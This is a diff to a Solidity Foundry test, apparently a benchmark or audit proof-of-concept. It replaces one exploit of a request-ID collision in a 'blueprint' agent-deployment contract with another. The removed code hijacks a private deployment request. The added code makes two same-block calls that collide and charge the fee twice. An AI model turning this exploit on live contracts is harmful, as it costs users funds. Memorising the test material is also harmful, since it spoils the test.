@@ -5,60 +5,37 @@ import "./ExhibitHarness.sol";
 contract Exploit_185_L07_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
-        // relies on two transactions landing in the same block (same block.timestamp)
         _impact("cond_specific_timing", 1);
 
-        address attacker = vm.addr(0xBAD);
-        address workerA = address(0x1111);
-        address workerB = address(0x2222);
-        string memory proposal = "cHJvcG9zYWwtYmFzZTY0LWRhdGE=";
-        string memory urlA = "https://worker-a.crestal.network";
-        string memory urlB = "https://worker-b.crestal.network";
-        bytes32 projA = bytes32(uint256(0x1111));
-        bytes32 projB = bytes32(uint256(0x2222));
+        address attacker = address(0xA11CE);
+        address feeWallet = address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578);
 
-        // ---- first private deployment request (same block for everything below) ----
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _victim(feeWallet);
+        _measureToken(address(mockToken));
+
+        // Admin setup: enable mockToken and set create-agent fee.
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100 ether);
+
+        // Fund attacker and approve the protocol.
+        mockToken.mint(attacker, 1000 ether);
+
         vm.startPrank(attacker);
-        bytes32 rid1 = blueprint.createProjectIDAndPrivateDeploymentRequest(projA, proposal, workerA, urlA);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        // Two calls in the same block for the same projectId, different serverURL.
+        bytes32 req1 = blueprint.createAgentWithToken(
+            projectId, "base64Proposal", address(0), "server1", address(mockToken)
+        );
+        bytes32 req2 = blueprint.createAgentWithToken(
+            projectId, "base64Proposal", address(0), "server2", address(mockToken)
+        );
         vm.stopPrank();
 
-        (BlueprintCore.Status st1, address w1) = blueprint.requestDeploymentStatus(rid1);
-        assertEq(uint8(st1), uint8(BlueprintCore.Status.Pickup), "first request not in Pickup status");
-        assertEq(w1, workerA, "first request not assigned to workerA");
-
-        // ---- Attempt 1 (hypothesis literal): same projectId, different privateWorkerAddress/serverURL ----
-        bool secondCallOk = false;
-        bytes32 rid2;
-        vm.startPrank(attacker);
-        try blueprint.createProjectIDAndPrivateDeploymentRequest(projA, proposal, workerB, urlB) returns (bytes32 r) {
-            secondCallOk = true;
-            rid2 = r;
-        } catch {}
-        vm.stopPrank();
-
-        bool collided = secondCallOk && (rid2 == rid1);
-
-        // ---- Attempt 2 (fallback): fresh projectId, same user/proposal/block, different worker/serverURL ----
-        if (!collided) {
-            vm.startPrank(attacker);
-            bytes32 rid3 = blueprint.createProjectIDAndPrivateDeploymentRequest(projB, proposal, workerB, urlB);
-            vm.stopPrank();
-            collided = (rid3 == rid1);
-        }
-
-        // ---- assert harmful outcome: colliding requestID overwrote the first private request ----
-        assertTrue(collided, "private deployment requestIDs are unique - no collision/overwrite possible");
-
-        (, address wAfter) = blueprint.requestDeploymentStatus(rid1);
-        assertEq(wAfter, workerB, "first request's designated worker was not overwritten by second request");
-
-        // ---- workerA (the originally designated worker) can no longer finalize request 1 ----
-        bool workerACanFinalize = false;
-        vm.startPrank(workerA);
-        try blueprint.submitProofOfDeployment(projA, rid1, "cHJvb2Y=") {
-            workerACanFinalize = true;
-        } catch {}
-        vm.stopPrank();
-        assertFalse(workerACanFinalize, "workerA can still finalize the hijacked request");
+        // Harmful outcome: colliding request IDs and double fee payment.
+        assertEq(req1, req2, "request IDs should collide");
+        assertEq(mockToken.balanceOf(feeWallet), 200 ether, "fee should be paid twice");
     }
 }
